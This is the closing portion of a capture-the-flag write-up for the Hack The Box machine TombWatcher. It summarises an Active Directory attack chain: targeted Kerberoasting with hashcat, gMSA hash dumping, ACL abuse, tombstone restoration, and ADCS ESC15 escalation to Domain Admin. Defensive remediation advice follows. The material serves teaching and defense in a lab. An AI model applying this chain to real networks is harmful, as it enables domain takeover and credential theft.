+<figure><img src="../../assets/img/writeups/tombwatcher-29.webp" alt="Evil-WinRM session as administrator reading C:\Users\Administrator\Desktop\root.txt with the flag redacted." width="1167" height="252" loading="lazy" decoding="async"><figcaption>Domain Admin WinRM session reading root.txt (redacted).</figcaption></figure>
+
+<h2 id="7-machine-solved">7. Machine Solved</h2>
+<figure><img src="../../assets/img/writeups/tombwatcher-30.webp" alt="Hack The Box TombWatcher solved screen showing rank #6393, pwn date 19 Dec 2026, and +650 XP." width="795" height="548" loading="lazy" decoding="async"><figcaption>Machine solved: 19 December 2026.</figcaption></figure>
+<table>
+<thead>
+<tr>
+<th>Detail</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Machine Rank</td>
+<td>#6393</td>
+</tr>
+<tr>
+<td>Pwn Date</td>
+<td>19 Dec 2026</td>
+</tr>
+<tr>
+<td>Machine State</td>
+<td>Retired</td>
+</tr>
+<tr>
+<td>XP Earned</td>
+<td>+650</td>
+</tr>
+</tbody>
+</table>
+
+<h2 id="summary">Summary</h2>
+<table>
+<thead>
+<tr>
+<th>Stage</th>
+<th>Technique</th>
+<th>Outcome</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Targeted Kerberoasting</td>
+<td><code>WriteSPN</code> (<code>henry</code> → <code>alfred</code>) + <code>hashcat -m 13100</code></td>
+<td>Cracked <code>alfred</code> (<code>basketball</code>)</td>
+</tr>
+<tr>
+<td>Group &amp; gMSA Abuse</td>
+<td><code>AddSelf</code> into <code>Infrastructure</code> + <code>nxc --gmsa</code></td>
+<td>Dumped <code>ansible_dev$</code> NT hash</td>
+</tr>
+<tr>
+<td>ACL Escalation</td>
+<td><code>ForceChangePassword</code> → <code>sam</code> → <code>WriteOwner</code> → <code>john</code></td>
+<td>WinRM access &amp; <code>user.txt</code></td>
+</tr>
+<tr>
+<td>Tombstone Restoration</td>
+<td>Matched SID <code>-1111</code> → <code>Restore-ADObject</code> into <code>OU=ADCS</code></td>
+<td>Controlled restored <code>cert_admin</code></td>
+</tr>
+<tr>
+<td>ADCS ESC15 → DA</td>
+<td>Schema v1 <code>WebServer</code> Request Agent + <code>User</code> on-behalf-of + PKINIT</td>
+<td><code>Administrator</code> NT hash &amp; <code>root.txt</code></td>
+</tr>
+</tbody>
+</table>
+      </div>
+
+      <section class="findings" aria-labelledby="findings-title">
+        <h2 id="findings-title">Findings and fixes.</h2>
+        <p class="findings__lead">What I would put in the client report: what broke, and what closes it.</p>
+        <div class="findings__grid">
+          <div><h3>What broke</h3><ul><li>Multi-hop object-control delegation (<code>WriteSPN</code>, <code>AddSelf</code>, <code>ForceChangePassword</code>, <code>WriteOwner</code>) let a standard user traverse five identities into WinRM access.</li><li>Deleting <code>cert_admin</code> left its SID (<code>...-1111</code>) in the <code>WebServer</code> ADCS template ACL, while <code>john</code> held <code>GenericAll</code> over <code>OU=ADCS</code> and tombstone restoration was permitted.</li><li>The CA issued certificates from a Schema Version 1 <code>WebServer</code> template vulnerable to <strong>ESC15 (CVE-2024-49019)</strong>, allowing client-supplied Certificate Request Agent EKUs.</li><li><code>User</code> template enrollment allowed an enrollment agent to request certificates on behalf of <code>Administrator</code> without manager approval or restricted targets.</li></ul></div>
+          <div><h3>What closes it</h3><ul><li>Audit AD ACLs with BloodHound and remove non-essential <code>WriteSPN</code>, <code>AddSelf</code>, <code>WriteOwner</code>, and OU-wide <code>GenericAll</code> delegations; enforce strong passwords on service/delegated accounts.</li><li>Scrub orphaned SIDs from ADCS template ACLs after account deprovisioning and restrict tombstone restoration rights (<code>Reanimate Tombstones</code>) to Tier-0 administrators.</li><li>Patch CVE-2024-49019 on all Enterprise CAs, retire Schema Version 1 templates in favor of Schema Version 2+, and restrict <code>EnrolleeSuppliesSubject</code> on <code>WebServer</code>.</li><li>Require CA Manager approval or explicit enrollment agent restrictions (<code>Restrict Enrollment Agents</code>) before permitting on-behalf-of enrollment for privileged accounts.</li></ul></div>
+        </div>
+        <div class="lesson">
+          <h3>What I’d do differently</h3>
+          <p>Do not overlook Certipy’s unresolved SID warnings. When <code>john</code>’s WinRM session showed an empty home directory, the escalation vector wasn’t on disk — it was the orphaned <code>...-1111</code> SID in the <code>WebServer</code> ACL pointing straight to <code>CN=Deleted Objects</code> and <code>john</code>’s <code>GenericAll</code> on <code>OU=ADCS</code>.</p>
+        </div>
+        <p class="table-note">Flags are redacted. The full lab report is available on request.</p>
+      </section>
+
+      <a class="next-case" href="../hackthebox-media/">
+        <div>
+          <p class="next-case__title">Media</p>
+        </div>
+        <span class="next-case__arrow" aria-hidden="true">→</span>
+      </a>
+    </div>
+  </div>
+</article>
+
+</main>
+<footer class="site-footer">
+  <div class="wrap footer-grid">
+    <div>
+      <a class="footer-name" href="../../">Anlen Jeban</a>
+      <p>Red team and offensive security researcher. Chennai, India.</p>
+    </div>
+    <nav class="footer-nav" aria-label="Footer">
+      <a href="../../writing/">Writeups</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+      <a href="../../feed.xml">RSS</a>
+      <a href="https://www.linkedin.com/in/an1en/">LinkedIn</a>
+      <a href="https://github.com/An1En">GitHub</a>
+      <a href="mailto:anlenjeban7@gmail.com">Email</a>
+    </nav>
+    <p class="footer-note">© 2026 Anlen Jeban. Built by hand. No trackers.</p>
+  </div>
+</footer>
+<script src="../../assets/js/site.js" defer></script>
+</body>
+</html>
